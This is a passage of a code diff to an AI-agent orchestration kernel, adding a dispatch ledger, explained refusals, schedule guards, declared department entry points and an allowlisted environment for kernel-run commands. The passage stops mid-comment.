+        # The scan's BOUNDARY is stated, because a bounded measurement that reads as a whole one
+        # is the defect class this series is about: what was covered, so the reader knows what
+        # was not looked at.
+        summary += ("; the write scan covered " + ", ".join(str(r) for r in reachable)[:400]
+                    + " -- a write outside those roots was not measured")
+        env = {"outcome": "success" if code == 0 else "failure", "summary": summary,
+               "writes": measured,
+               "documentation": f"```\n{_keep_both_ends(output, SCRIPT_OUTPUT_CHARS).strip() or '(no output)'}\n```"}
+        try:
+            return self.submit(run["id"], env, code)
+        except TransitionError as e:
+            # The run was closed while its command ran: a cancel ('abandoned') or a lease sweep
+            # ('timeout'). The command DID run — its output and its exit code are in driver.log —
+            # and a raise here kills the heartbeat that was running it, so the result is RECORDED
+            # on the work's trail instead of being raised away. (The body path keeps its own rule:
+            # a late body result is still a contract breach. This is the script path only.)
+            if self.work.get_run(run["id"])["status"] == "running":
+                raise
+            status = self.work.get_run(run["id"])["status"]
+            stopped = "[stopped:" in output
+            note = (f"the command {'was stopped' if stopped else 'finished'} after its run was closed "
+                    f"({status}): {e}. The run is over, so the result is not the organization's; "
+                    f"the command's output is in driver.log.")
+            with write_txn(self.wconn):
+                self.work._event("task", node["id"], None, None, note, actor="kernel")
+            return {"work": self.work.get(node["parent_id"]), "run": run["id"], "stopped": stopped,
+                    "closed": status, "exit_code": code}
 
     def route_dept(self, title: str, intent: str) -> dict:
         """Which department should own new work, from their missions. `dept` is None when the model is off or
@@ -1854,9 +2792,23 @@ class Kernel:
                 "confidence": round(conf, 3), "source": "classifier"}
 
     def _failure_cause(self, task_id: str) -> str:
-        """Failure triage for an incident: the decision model's reading of the last failed run's log."""
-        r = self.wconn.execute("SELECT log_path FROM runs WHERE task_id=? AND status IN ('failed','timeout') AND "
-                               "log_path IS NOT NULL ORDER BY started_at DESC LIMIT 1", (task_id,)).fetchone()
+        """Failure triage for an incident: the MEASURED cause of the last failed run.
+
+        The kernel classifies every failed run from its own log when the run ends
+        (holon.execution.failure), so the incident names a measurement instead of a model's guess.
+        Measured 2026-11-06: the incidents on the live instance carried "Likely cause (decision
+        model, 89%): environment: a missing tool, file, permission, credential or network path" —
+        a guess, and the corpus says 263 of the failures were one permission fault and 40 were one
+        route timeout. The decision model is still asked when the log says nothing a rule can
+        classify: a guess labelled as a guess beats silence.
+        """
+        r = self.wconn.execute("SELECT log_path, failure_class FROM runs WHERE task_id=? AND status IN "
+                               "('failed','timeout') AND log_path IS NOT NULL ORDER BY started_at DESC LIMIT 1",
+                               (task_id,)).fetchone()
+        recorded = (r["failure_class"] if r else None)
+        if recorded and recorded != "unknown":
+            _, evidence = failure.classify_log(r["log_path"])
+            return f"\nMeasured cause: {recorded}" + (f" — {evidence}" if evidence else "") + "."
         try:
             tail = Path(r[0]).read_text(errors="replace")[-6000:] if r else ""
         except OSError:
@@ -2004,31 +2956,201 @@ class Kernel:
             raise TransitionError(f"run {run_id} is '{run['status']}' (nothing to finish)")
         return self.submit(run_id, None, exit_code)
 
-    def dispatch(self, employee_id: str, stage: str | None = None, task_id: str | None = None) -> dict | None:
+    def dispatches(self, limit: int = 20, dept: str | None = None) -> list[dict]:
+        """The dispatch ledger, read: what every dispatch did, and why it refused.
+
+        The OUTCOME of a dispatch is a row, written by the heartbeat before it spawns the
+        child -- because the child may die before it can write anything. This is the read
+        side of that, and it is the answer to the question the instance could not answer
+        before: *what are the agents doing, and why are they not doing more?*
+
+        Measured live 2026-11-12, an hour after the ledger existed: 3 dispatches and 129
+        refusals, every refusal saying the same thing -- "the work it could claim is
+        backing off after repeated failures". Nothing on any surface had said that.
+        """
+        out: list[dict] = []
+        # The department filter is applied BEFORE the limit, in SQL. Filtering after the fact
+        # means the limit has to be guessed: `LIMIT limit*6` returns fewer than asked whenever
+        # the last six rows are another department's, which is exactly what a reader asking
+        # "what did OSS-GROWTH do?" gets on a busy instance.
+        #
+        # And the employee and department come from the JOIN, not from one `org.employee()`
+        # call per row: the ledger's reader is the thing an operator asks when they want to
+        # know what the organisation is doing, and a query that costs a lookup per row stops
+        # being usable at the size the ledger actually reaches.
+        cols = ("d.id, d.schedule_id, d.employee_id, d.stage, d.spawned_at, d.finished_at, "
+                "d.outcome, d.why, d.run_id, e.name AS employee, p.slug AS dept")
+        if dept:
+            ids = [e["id"] for e in self.org.employees(dept)]
+            if not ids:
+                return []
+            marks = ",".join("?" * len(ids))
+            rows = self.wconn.execute(
+                f"SELECT {cols} FROM dispatches d LEFT JOIN employees e ON e.id = d.employee_id "
+                f"LEFT JOIN departments p ON p.id = e.dept_id "
+                f"WHERE d.employee_id IN ({marks}) ORDER BY d.spawned_at DESC LIMIT ?",
+                (*ids, int(limit))).fetchall()
+        else:
+            rows = self.wconn.execute(
+                f"SELECT {cols} FROM dispatches d LEFT JOIN employees e ON e.id = d.employee_id "
+                f"LEFT JOIN departments p ON p.id = e.dept_id "
+                f"ORDER BY d.spawned_at DESC LIMIT ?", (int(limit),)).fetchall()
+        return [dict(r) for r in rows]
+
+    def _refusal_reason(self, emp: dict, employee_id: str) -> str:
+        """WHY a dispatch found nothing -- in words, naming the cause.
+
+        Four different refusals used to print one line, and the reader could not tell a
+        department starved of BUDGET from one starved of WORK -- which need opposite
+        responses. Measured 2026-11-12: `oss-growth` was over its daily cap and could claim
+        nothing, and the instance said `nothing to do for emp_...`, the same line it prints
+        when there is genuinely no work.
+
+        The causes are already computed a few lines above every claim, so naming them costs
+        one function and one line per cause.
+        """
+        why = []
+        if emp["dept_id"] in set(self.over_budget()):
+            cap = self.budget(emp["dept"])
+            use = self.budget_usage(emp["dept_id"])
+            attempts = cap.get("max_runs_per_dept_per_day") or 0
+            results = cap.get("max_results_per_dept_per_day") or attempts
+            # NAME THE NUMBER THAT REFUSED. A refusal that says "over its daily run cap (3 of
+            # 3)" when the 3 were three crashes and no work was delivered is a sentence that
+            # points at the wrong lever: the operator would raise the cap, and the right move
+            # was to fix the crash.
+            if results and use["results_last_24h"] >= results:
+                why.append(f"{emp['dept']} has delivered its allowance for the day "
+                           f"({use['results_last_24h']} of {results} results)")
+            if attempts and use["runs_last_24h"] >= attempts:
+                why.append(f"{emp['dept']} has used its daily attempt ceiling "
+                           f"({use['runs_last_24h']} of {attempts} runs started)")
+        if emp["dept_id"] in set(self.smoke_blocked()):
+            why.append(f"{emp['dept']}'s smoke checks are failing")
+        if self.backed_off():
+            why.append("the work it could claim is backing off after repeated failures")
+        if not why:
+            running = self.wconn.execute(
+                "SELECT count(*) FROM runs WHERE employee_id=? AND status='running'",
+                (employee_id,)).fetchone()[0]
+            if running >= (emp["max_concurrency"] or 1):
+                why.append(f"it already has {running} run(s) in flight "
+                           f"(max {emp['max_concurrency']})")
+        return "; ".join(why) or "no claimable work"
+
+    def dispatch(self, employee_id: str, stage: str | None = None, task_id: str | None = None,
+                 dispatch_id: str | None = None) -> dict | None:
         emp = self.org.employee(employee_id)
+        # The ledger's promise is "the outcome of every dispatch is a ROW". The background path
+        # honours it -- `_spawn_dispatch` calls `begin_dispatch` and hands the id to the child
+        # that fills in the outcome -- but the FOREGROUND path called `dispatch()` with no id,
+        # and `record_dispatch(None, ...)` returns at its first line: **no row at all**, not even
+        # a refusal. So `holon tick --foreground` -- the path a person runs by hand when the
+        # instance is stuck, and the path every test takes -- left `holon dispatches` empty, the
+        # doctor's `dispatch.dead` check with nothing to see, and the AOS liveness check with no
+        # `last_run`, exactly when a person asked "what are the agents doing?" by hand. The row is
+        # created here, so the ledger's completeness stops depending on which path the tick took.
+        if not dispatch_id:
+            dispatch_id = self.begin_dispatch(None, employee_id, stage)
+        try:
+            return self._dispatch(emp, employee_id, stage, task_id, dispatch_id)
+        except Exception as e:
+            # A dispatch that DIES is a row whose outcome says so, whatever path it took: the
+            # heartbeat's own crash handler writes it for the background path, and this is the
+            # same promise for the foreground one.
+            self.record_dispatch(dispatch_id, "crashed", f"{type(e).__name__}: {e}")
+            raise
+
+    def _dispatch(self, emp: dict, employee_id: str, stage: str | None, task_id: str | None,
+                  dispatch_id: str) -> dict | None:
+        # A WAKE honours the BACKOFF. Measured 2026-11-12: the backoff gated the script lane
+        # (this file's tick) and a board view, but NOT the wake path — so a body woken every
+        # fifteen minutes re-claimed the same failing task immediately, and one task carried
+        # FIFTEEN runs while the schedule looked healthy. A stage whose runs keep failing waits
+        # 10 minutes, then 20, then 40; a wake that ignores that wait is not a wake, it is a
+        # retry loop with a clock on it.
+        if task_id is None:
+            backed = set(self.backed_off())
+            if backed and not self._claimable_for(employee_id, stage, backed):
+                why = "the only work it could claim is backing off after repeated failures"
+                self.record_dispatch(dispatch_id, "refused", why)
+                return {"stage": stage, "dispatched": False, "why": why}
         # checked inside the claim's transaction: two wakes due in one tick must not both start
         claimed = self.claim(stage, employee_id, emp["driver"], task_id, max_running=emp["max_concurrency"])
         if claimed is None:
-            return None
+            # A REFUSAL IS A REFUSAL, not a silence. `None` reads as "the dispatch did not
+            # happen", which is the same as "the dispatch found nothing" -- and neither of
+            # them is what happened.
+            why = self._refusal_reason(emp, employee_id)
+            self.record_dispatch(dispatch_id, "refused", why)
+            return {"stage": stage, "dispatched": False, "why": why}
+        # The outcome is recorded BEFORE the body runs: a dispatch that dies inside the harness
+        # still has a row saying it claimed work, so the doctor can tell "it never started" from
+        # "it started and the body took it down".
+        self.record_dispatch(dispatch_id, "dispatched", None, claimed.run["id"])
         return self.run_driver(claimed, emp["driver"])
 
     def tick(self, foreground: bool = False) -> dict:
         """Idempotent heartbeat; call it from any timer (systemd, cron, a harness scheduler)."""
         salvaged = self._salvage()
+        # The adopted estate, observed on the same heartbeat that observes everything else. It had no
+        # automatic caller at all — `reconcile` was a manual command — so every adopted row went stale
+        # an hour after anyone last ran it and the doctor's `automation.unseen` fired on every tick.
+        # Best-effort by contract: a probe that cannot run must not take the heartbeat with it.
+        try:
+            from holon.execution import automations
+            automations.reconcile_if_due(self)
+        except Exception:
+            pass
         swept = self.work.sweep_leases()
+        # BEFORE anything claims: a stage whose work is already closed can never land, and a
+        # board that offers it wastes a dispatch and a body's run. Measured live 2026-11-14:
+        # 883 of 2,106 ready stages were orphaned this way.
+        orphaned = self.work.sweep_orphans()
         triggered = self.triggers(swept)
         notified = self.notify()
         delivered = self._deliver()
         fired = []
         for s in self.schedules.take_due():
             if s["kind"] == "recurring":
-                fired.append(self._fire_recurring(s))
+                # THE RECURRING BRANCH IS GUARDED LIKE THE WAKE BRANCH, and it was the only one
+                # that was not. `_fire_recurring` resolves a plan and its parent work through
+                # `work.get`, which raises `NotFound` on a missing row — so one malformed schedule
+                # row aborted `tick()` for EVERY later schedule, and `take_due` had already
+                # advanced their `next_run_at` in its own transaction, so those windows were gone
+                # with no row saying so. Measured while red-teaming this design: the wake branch
+                # has had this guard since the dispatch ledger, and the branch above it never did.
+                try:
+                    fired.append(self._fire_recurring(s))
+                except Exception as e:  # one bad row must not end the organization's heartbeat
+                    self.schedules.record_outcome(s["id"], False)
+                    fired.append({"schedule": s["id"], "error": str(e)})
                 continue
             if foreground:
                 try:
                     res = self.dispatch(s["employee_id"], s["stage"])
+                    # A REFUSAL IS NOT A DISPATCH, and the two are not the same kind of thing.
+                    #
+                    # The SCHEDULE'S outcome stays a success: the wake ran, and the dispatch
+                    # answered. A refusal is a normal answer -- over its ceiling, backing off,
+                    # smoke-blocked, at its concurrency cap -- and `failure_streak` is what
+                    # opens an incident ("schedule X keeps failing"), so charging a budget
+                    # pause to it would open an incident against a wake that did nothing
+                    # wrong. A schedule that really failed is the CLI's except path, which
+                    # records the failure.
                     self.schedules.record_outcome(s["id"], True)
-                    fired.append({"schedule": s["id"], "dispatched": bool(res)})
+                    # The TICK'S REPORT reads the field the dispatch set, not the shape of the
+                    # return value: `bool(res)` read a refusal -- a dict, and a dict is
+                    # truthy -- as "the dispatch happened", so the heartbeat's own record of
+                    # what it did counted every refusal as work.
+                    #
+                    # The ABSENCE of the marker means a dispatch: a refusal says
+                    # `dispatched: False` explicitly, and a dispatch returns the run's own
+                    # dict, which has no such field. So the default is True.
+                    out = {"schedule": s["id"], "dispatched": bool((res or {}).get("dispatched", True))}
+                    if not out["dispatched"]:
+                        out["why"] = (res or {}).get("why")
+                    fired.append(out)
                 except Exception as e:  # one failing employee must not stop the organization's heartbeat
                     self.schedules.record_outcome(s["id"], False)
                     fired.append({"schedule": s["id"], "error": str(e)})
@@ -2061,8 +3183,11 @@ class Kernel:
             (clock_dir / "last_tick").write_text(str(int(datetime.now(timezone.utc).timestamp())))
         except OSError:
             pass
-        return {"swept": swept, "triggered": triggered, "fired": fired, "notified": notified, "delivered": delivered,
-                "salvaged": salvaged}
+        return {"swept": swept, "orphaned": len(orphaned), "triggered": triggered, "fired": fired, "notified": notified, "delivered": delivered,
+                "salvaged": salvaged,
+                # how many feedback loops RAISED. The summary line said how many fired and never
+                # whether any had stopped: a tick with every loop broken read the same as a clean one.
+                "trigger_failures": list(getattr(self, "_trigger_failures", []))}
 
     def _salvage(self) -> list[str]:
         """A run whose lease expired but whose agent wrote its result (its dispatcher died after the harness
@@ -2101,14 +3226,53 @@ class Kernel:
             self.work.post_message("event", f"work:{wid}", f"{s['event']}\n{payload}", task_id=wid)
         return out
 
+    def _command_resolves(self, cmd: str) -> bool:
+        """Does this command resolve on this machine? The module-level rule, kept as a method
+        because `_fire_recurring` and `run_script` both call it on the kernel."""
+        return command_resolves(cmd)
+        return shutil.which(token) is not None
+
     def _fire_recurring(self, s: dict) -> dict:
-        """A fresh instance of the recurring plan, unless its work was cancelled (the schedule is turned off)
-        or the previous instance is still open (this firing is skipped, so slow work never piles up)."""
+        """A fresh instance of the recurring plan, unless its work was cancelled (the schedule is turned off),
+        its command no longer exists (same, with the reason), or the previous instance is still open (this
+        firing is skipped, so slow work never piles up)."""
         plan = self.work.get(s["template_id"])
         source = self.work.get(plan["parent_id"])
         if source["status"] == "cancelled":
             self.schedules.set_enabled(s["id"], False)
             return {"schedule": s["id"], "disabled": f"its work {source['id']} was cancelled"}
+        # THE PLAN ITSELF, NOT ONLY ITS PARENT. This checked `source['status']` and never the
+        # plan's, so `holon task cancel <plan_id>` — cancelling the template while the operation's
+        # work stayed open — left the schedule firing copies of a cancelled plan forever, with
+        # every guard green. A cancelled template is the same fact as a cancelled work, one level
+        # down, and it stops the schedule for the same reason.
+        if plan["status"] == "cancelled":
+            self.schedules.set_enabled(s["id"], False)
+            return {"schedule": s["id"], "disabled": f"its plan {plan['id']} was cancelled"}
+        # THE COMMAND MUST STILL EXIST. A schedule firing a command that is not there fails
+        # on every tick and reports it as a run failure — which reads as "the work is
+        # failing" when the truth is "the work is gone".
+        #
+        # AND THE APPROVAL MUST BE THERE — AND IT WAS NEVER ACTUALLY READ. This called
+        # `approved_plan(s['template_id'])`, but `template_id` IS the plan task, and `approved_plan`
+        # takes a WORK id (`stages(work_id, 'approve', 'done')`, then `needs(approve_id)` to reach the
+        # plan). So it returned None on every call, `or {}` made `cmd` the empty string, and
+        # `if cmd and ...` skipped the command gate — the pre-flight below was UNREACHABLE. The one
+        # guard written to stop a dead command firing forever had never run.
+        approved = self.work.approved_plan(source["id"])
+        if approved is None:
+            self.schedules.set_enabled(s["id"], False)
+            return {"schedule": s["id"], "disabled": f"its work {source['id']} has no approved plan"}
+        cmd = ((approved.get("output") or {}).get("body") or {}).get("command") or ""
+        if cmd and not self._command_resolves(cmd):
+            missing = cmd.split(" ")[0]
+            self.schedules.set_enabled(s["id"], False)
+            with write_txn(self.wconn):
+                self.work._event("schedule", s["id"], None, None,
+                                 f"disabled: its command does not resolve on this machine "
+                                 f"({missing}); a schedule that cannot run is not a schedule",
+                                 actor="kernel")
+            return {"schedule": s["id"], "disabled": f"its command does not resolve: {missing}"}
         prev = self.wconn.execute(
             "SELECT id FROM tasks WHERE stage IS NULL AND requested_by=? AND status NOT IN "
             f"({','.join('?' * len(vocab.TERMINAL))})", (f"recurring:{plan['id']}", *vocab.TERMINAL)).fetchone()
@@ -2119,9 +3283,88 @@ class Kernel:
             return {"schedule": s["id"], "skipped": prev[0]}
         return {"schedule": s["id"], "recurring_work": self.work.instantiate_recurring(s["template_id"])["id"]}
 
+    # ── what happened to a dispatch ──────────────────────────────────────────────────────────
+    #
+    # A dispatch is the heartbeat's CHILD PROCESS. It is spawned, it does the claiming, it runs
+    # the body, and it reports what happened. Until 2026-11-12 the report was a line in
+    # `execution/runtime/dispatch.log` -- and that file had NO consumer. Measured that day: a
+    # dispatch died 246 times in an hour with every guard green. The clock ticked, every schedule
+    # still read live, the doctor was silent, the backup ran, and the only evidence was a
+    # traceback in a log nothing read.
+    #
+    # So the outcome is a ROW. The tick writes the dispatch BEFORE it spawns the child, because
+    # the child may die before it can write anything -- an OOM kill, a SIGKILL, a crash in the
+    # interpreter itself. A dispatch that started and never reported is detectable: it has no
+    # outcome, and its run is not alive.
+
+    def begin_dispatch(self, schedule_id: str | None, employee_id: str | None,
+                       stage: str | None) -> str:
+        """Record a dispatch the moment it is decided, before anything is spawned.
+
+        Best-effort by contract: a ledger that cannot be written must not stop the heartbeat
+        from doing its work. A dispatch with no row is a dispatch the doctor cannot see, so the
+        failure is worth a line in the dispatch log -- but the heartbeat goes on.
+        """
+        did = new_id("dispatch")
+        try:
+            with write_txn(self.wconn):
+                self.wconn.execute(
+                    "INSERT INTO dispatches (id, schedule_id, employee_id, stage, spawned_at) VALUES (?,?,?,?,?)",
+                    (did, schedule_id, employee_id, stage, now()))
+        except sqlite3.Error as e:
+            # **NOT THE DISPATCH LOG.** The audit's finding 4 was "the one file where all of it
+            # is written has no consumer", and the fix moved the ledger's successes into a
+            # table. The FAILURE path was left writing to that same dead file -- so the one
+            # case where the ledger lost a row was the one case nobody could see. A dispatch
+            # with no row is a dispatch the doctor's `dispatch.dead` check cannot find, and a
+            # check that cannot see it cannot report it.
+            #
+            # So the failure goes to the audit trail, which HAS a consumer (`holon events`,
+            # `holon audit walk`, the chain verifier): the ledger is the hash-chained record
+            # of what the organisation did, and a row it could not write belongs in it.
+            self._dispatch_log(f"could not record the dispatch {did}: {e}")
+            try:
+                self.work._event("dispatch", did, None, "unrecorded",
+                                 f"the dispatch ledger could not record this dispatch: {e}")
+            except Exception:
+                pass   # the trail is down too; the line in the dispatch log is all that is left
+        return did
+
+    def record_dispatch(self, dispatch_id: str | None, outcome: str, why: str | None = None,
+                        run_id: str | None = None) -> None:
+        """Say how a dispatch ended. One writer per outcome, and the vocabulary is closed.
+
+        `outcome` is checked against `vocab.DISPATCH_OUTCOMES` because a row that says something
+        else is a row no reader can interpret: the doctor's checks group by outcome, and an
+        unknown word would fall out of every group and read as "no outcome at all".
+        """
+        if outcome not in vocab.DISPATCH_OUTCOMES:
+            raise ValueError(f"unknown dispatch outcome {outcome!r}; "
+                             f"it must be one of {vocab.DISPATCH_OUTCOMES}")
+        if not dispatch_id:
+            return
+        try:
+            with write_txn(self.wconn):
+                self.wconn.execute(
+                    "UPDATE dispatches SET finished_at=?, outcome=?, why=?, "
+                    "run_id=COALESCE(?, run_id) WHERE id=?",
+                    (now(), outcome, (why or None) and why[:500], run_id, dispatch_id))
+        except sqlite3.Error as e:
+            self._dispatch_log(f"could not record the outcome of {dispatch_id}: {e}")
+
+    def _dispatch_log(self, line: str) -> None:
+        """One line in the dispatch log -- the file that had no consumer until the row existed."""
+        try:
+            self.home.runtime_dir.mkdir(parents=True, exist_ok=True)
+            with open(self.home.runtime_dir / "dispatch.log", "a") as fh:
+                fh.write(f"{now()} {line}\n")
+        except OSError:
+            pass
+
     def _spawn_dispatch(self, employee_id: str, stage: str | None, schedule_id: str) -> None:
+        did = self.begin_dispatch(schedule_id, employee_id, stage)
         self._spawn([sys.executable, "-m", "holon", "--home", str(self.home.root), "dispatch", "--as", employee_id,
-                     "--schedule", schedule_id] + (["--stage", stage] if stage else []))
+                     "--schedule", schedule_id, "--dispatch-id", did] + (["--stage", stage] if stage else []))
 
     def _spawn(self, cmd: list[str]) -> None:
         log = self.home.runtime_dir / "dispatch.log"
@@ -2137,9 +3380,17 @@ class Kernel:
                 *((c.get("class") or {}).get(work.get("task_class") or "", {}).get("commands", []))]
 
     def _check_env(self) -> dict:
-        """The kernel's environment for a command it runs itself: no Chair, employee or run credential."""
-        env = {k: v for k, v in os.environ.items() if k not in ("HOLON_CHAIR_KEY", "HOLON_KEY", "HOLON_RUN_TOKEN")}
-        return {**env, "HOLON_HOME": str(self.home.root)}
+        """The kernel's environment for a command it runs itself: an ALLOWLIST, not a denylist.
+
+        It used to be the whole environment minus three credential names. Measured 2026-11-12 on
+        a script-lane command: the command saw HOLON_CHAIR_KEY_FILE, AWS_SECRET_ACCESS_KEY and a
+        provider API key, read the Chair key out of the first, read work.db and memory.db, and a
+        fragment of the Chair key landed IN THE WORK'S OWN OUTPUT — which the heartbeat writes
+        into the database and into a report nobody reads. The script lane runs unattended, so the
+        token-less lane was the most privileged path in the kernel: it carried more than any body
+        gets. A body gets an allowlist (`kernel_env`); a command the kernel runs gets the same one.
+        """
+        return {**kernel_env(self.home), "HOLON_HOME": str(self.home.root)}
 
     def run_checks(self, work: dict) -> list[dict]:
         """Run the work's checks in its workdir. Every result is posted on the work (the verifier reads it
@@ -2193,6 +3444,106 @@ class Kernel:
     def scope_fingerprint(self) -> str:
         import hashlib
         return hashlib.sha256(json.dumps(self.scopes(), sort_keys=True).encode()).hexdigest()[:12]
+
+    # ── a department's entry points: what it runs, declared in one place ──
+    #
+    # `scope()` answers "what may this department touch". This answers the other half --
+    # "what does it run" -- which nothing answered. The two together are the department:
+    # reach plus surface. Declaring them is what lets `holon dept` list a department's
+    # commands instead of an agent guessing a filename, and what lets lint fail when a
+    # script appears that nobody declared.
+    def dept_entrypoints(self, dept_slug: str | None = None) -> list[dict]:
+        """Every declared entry point: {dept, name, help, command, argv, path, exists}.
+
+        `command` is a string split with `shlex` (never a shell), so a declaration
+        cannot smuggle a pipeline or a redirect. `path` is the first argv token resolved
+        against the department's roots, and `exists` is the lint's handle: a declaration
+        naming a missing file is a declared surface that cannot run.
+        """
+        import shlex
+        declared = self.config.get("dept") or {}
+        slugs = [dept_slug] if dept_slug else sorted(declared)
+        out: list[dict] = []
+        for slug in slugs:
+            block = declared.get(slug)
+            if not isinstance(block, dict):
+                continue
+            entries = block.get("entrypoints") or []
+            if not isinstance(entries, list):
+                continue
+            for raw in entries:
+                if not isinstance(raw, dict):
+                    continue
+                name = str(raw.get("name") or "").strip()
+                command = str(raw.get("command") or "").strip()
+                if not name or not command:
+                    continue
+                # A declaration may carry the argv its script REQUIRES. Measured
+                # 2026-11-16: 8 of the 17 live declarations died on invocation -- 7 at the
+                # script's own argparse (a required --domain/--url the declaration never
+                # supplied) and 1 on empty stdin. A declared address that cannot be run as
+                # declared is worse than no address, because the listing says it works.
+                raw_args = raw.get("args") or []
+                default_args = [str(a) for a in raw_args] if isinstance(raw_args, list) else []
+                try:
+                    argv = shlex.split(command)
+                except ValueError:
+                    argv = command.split()
+                head = argv[0] if argv else ""
+                # Resolve a relative declaration to the path it names.
+                #
+                # Measured twice on 2026-11-16, because both obvious rules are wrong:
+                #  * taking the first scope root where the file EXISTS and falling back to
+                #    the instance root otherwise made a MISSING script resolve to a
+                #    different path than the error names, and the `dept run` fence then
+                #    measured one tree while execution used another;
+                #  * taking the first root unconditionally broke every live declaration,
+                #    because the instance spells them instance-relative
+                #    (`departments/<slug>/scripts/x.py`) and the root is already
+                #    `<home>/departments/<slug>`, so joining produced a DOUBLED root and
+                #    every entry point reported missing.
+                # So: try the instance root first (the spelling the instance uses), then
+                # each department root (the spelling a department-relative declaration
+                # uses), and take the first candidate that exists. A declaration naming
+                # nothing that exists resolves to the instance-root candidate, so the
+                # error reports the path an operator would expect to create.
+                # WHICH TOKEN IS THE SCRIPT. An interpreter prefix is legitimate
+                # (`/usr/bin/python3 scripts/build.py`), and taking argv[0] made the
+                # INTERPRETER the entry point: the declaration passed the existence check
+                # while the script it names was missing, and the scope fence measured
+                # /usr/bin/python3 rather than the department's file. Measured
+                # 2026-11-16: `/usr/bin/python3 scripts/nope.py` with no such file
+                # reported exists=True and lint was silent.
+                tokens = [tok for tok in argv if tok]
+                script_tok = next(
+                    (tok for tok in tokens if tok.endswith((".py", ".sh"))),
+                    head)
+                path = Path(script_tok).expanduser() if script_tok else None
+                if path is not None and not path.is_absolute():
+                    roots = [Path(r) for r in self.scope(slug).get("roots") or []]
+                    candidates = [self.home.root / path, *[r / path for r in roots]]
+                    path = next((c for c in candidates if c.exists()), candidates[0])
+                out.append({
+                    "dept": slug,
+                    "name": name,
+                    "help": str(raw.get("help") or ""),
+                    "command": command,
+                    "argv": argv,
+                    "args": default_args,
+                    "path": str(path) if path else "",
+                    # is_file(), not exists(): a directory named `scripts` satisfied
+                    # exists() and read as a declared, runnable entry point.
+                    "exists": bool(path and path.is_file()),
+                })
+        return out
+
+    def dept_entrypoint(self, dept_slug: str, name: str) -> dict:
+        """One declared entry point, or LookupError naming what does exist."""
+        found = [e for e in self.dept_entrypoints(dept_slug) if e["name"] == name]
+        if not found:
+            have = ", ".join(e["name"] for e in self.dept_entrypoints(dept_slug)) or "none"
+            raise LookupError(f"no entry point {name!r} in {dept_slug}; declared: {have}")
+        return found[0]
 
     # ── smoke: the infrastructure a department runs on, checked before its agents run ──
     def smoke_checks(self, dept: str | None = None) -> list[dict]:
@@ -2331,31 +3682,54 @@ class Kernel:
     def smoke_results(self, max_age_min: float | None = None) -> list[dict]:
         """The last smoke results; re-run when older than `max_age_min` (default [smoke] every_min)."""
         raw = self._setting("smoke")
-        cached = json.loads(raw) if raw else None
+        ts, rows = _smoke_payload(raw)
         age = float(self.config["smoke"]["every_min"] if max_age_min is None else max_age_min)
-        if cached and cached["ts"] > (datetime.now(timezone.utc) - timedelta(minutes=age)).strftime(
-                "%Y-%m-%dT%H:%M:%S.%fZ"):
-            return cached["results"]
+        fresh = ts and ts > (datetime.now(timezone.utc) - timedelta(minutes=age)).strftime(
+            "%Y-%m-%dT%H:%M:%S.%fZ")
+        if fresh:
+            return rows
         # Read-only mode: the cache is stale or absent and re-running would write it. Running the
         # checks is not the doctor's job when it cannot record them, and a probe that leaves state
         # behind is exactly what `--mode ro` promises not to be (2026-10-30: `holon --home …
         # --mode ro doctor` died at this INSERT on a live instance, so the read-only door closed
         # off the one instrument that says whether the boundary is on). Serve the stale cache --
-        # the findings are then dated, not invented -- and report the staleness to the caller.
+        # the findings are then labelled, not invented -- and report the staleness to the caller.
         if self.readonly:
-            return (cached or {}).get("results", [])
+            return rows
         return self.run_smoke() if self.smoke_checks() else []
+
+    def smoke_verdict_ts(self) -> str | None:
+        """When the smoke results being served were measured, as the cache records it.
+
+        `smoke_results()` either re-runs the checks -- so its answer is as of now -- or serves the
+        cache, so its answer is as of `ts`. It returned only the rows, and the one fact that tells
+        those two apart was read to decide between them and then dropped. The read-only door is
+        where that matters: it serves a stale cache on purpose, and `doctor` is the instrument an
+        agent trusts to say how old its own answer is. A caller that cannot date a verdict cannot
+        tell a live one from a two-day-old one, and both read as "the live state".
+        """
+        raw = self._setting("smoke")
+        # A timestamp is returned only when it is a STRING: this method's answer is interpolated
+        # into the doctor's message, so a numeric `ts` used to reach the operator as
+        # "measured at 12345". Same reader as the other two -- see `_smoke_payload`.
+        ts, _ = _smoke_payload(raw)
+        return ts
 
     def smoke_blocked(self) -> list[str]:
         """Departments whose agents wait: a critical check of theirs, or one for everyone, failed last time.
         The incident department is never blocked, so it can fix what broke. Uses the cache only: the gate
         never runs commands inside a claim."""
         raw = self._setting("smoke")
-        failed = [r for r in (json.loads(raw)["results"] if raw else []) if r["critical"] and not r["ok"]]
+        # One reader for the whole family (see `_smoke_payload`): a cache whose `results` is an
+        # object rather than a list blocks nobody, rather than raising inside the claim gate.
+        # This is the reader an agent's claim goes through, which is why it cannot be the one
+        # that assumes the most.
+        _, rows = _smoke_payload(raw)
+        failed = [r for r in rows if r.get("critical") and not r.get("ok")]
         if not failed:
             return []
-        everyone = any(r["dept"] is None for r in failed)
-        slugs = {r["dept"] for r in failed if r["dept"]}
+        everyone = any(r.get("dept") is None for r in failed)
+        slugs = {r.get("dept") for r in failed if r.get("dept")}
         spare = self.config["healing"]["incident_dept"]
         return [d["id"] for d in self.org.depts() if d["slug"] != spare and (everyone or d["slug"] in slugs)]
 
@@ -2367,11 +3741,72 @@ class Kernel:
         return {k: int(v) for k, v in b.items()}
 
     def budget_usage(self, dept_id: str) -> dict:
+        """How much of a department's day is spent: what it STARTED, and what it PRODUCED.
+
+        Two numbers, because they answer two different questions and the answer to one is not
+        the answer to the other. Measured live 2026-11-12, last 24 hours:
+
+            tools            8 started,  1 produced a result
+            executive        8 started,  2 produced a result
+            oss-growth       5 started,  0 produced a result
+            career-pipeline  5 started,  5 produced a result
+            freelance-agency 2 started,  2 produced a result
+
+        `oss-growth` had 4 crashes and a timeout and produced NOTHING, and its seven scheduled
+        operations could not start: the failures had spent the allowance the operations needed.
+        The budget is of WORK, so it counts work delivered; the runaway bound is a separate
+        ceiling over attempts (see `over_budget`).
+        """
         since = (datetime.now(timezone.utc) - timedelta(days=1)).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
-        running, today = self.wconn.execute(
-            "SELECT sum(r.status='running'), sum(r.started_at>?) FROM runs r JOIN tasks t ON t.id=r.task_id "
-            "WHERE t.dept_id=?", (since, dept_id)).fetchone()
-        return {"running": running or 0, "runs_last_24h": today or 0}
+        # NO JOIN, and EVERY COUNT IS INSIDE THE WINDOW.
+        #
+        # Two mistakes were made here and the doctor caught both, which is the thing this whole
+        # series is about. First: a LEFT JOIN on `outputs` MULTIPLIES the run rows, so every
+        # count taken over them inflates with the number of outputs per run. Second, and worse:
+        # the results count had no date filter at all, so it counted every result the department
